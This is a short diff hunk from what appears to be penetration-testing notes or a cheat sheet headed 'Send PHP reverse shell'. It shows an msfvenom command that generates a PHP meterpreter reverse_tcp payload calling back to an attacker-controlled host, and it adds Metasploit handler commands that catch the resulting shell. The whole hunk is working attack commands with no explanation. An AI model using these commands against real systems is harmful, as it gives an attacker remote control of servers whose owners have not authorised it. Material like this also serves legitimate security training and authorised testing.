@@ -1356,8 +1356,17 @@ Send PHP reverse shell
 
 `msfvenom -p php/meterpreter/reverse_tcp LHOST=[IP Address of Host Machine] LPORT=4444 -f raw`
 
+`msfconsole`
 
+`use exploit/multi/handler`
 
+`set payload php/meterpreter/reverse_tcp`
+
+`set LHOST [IP]`
+
+`set LPORT [PORT]`
+
+`run`
 
 
 
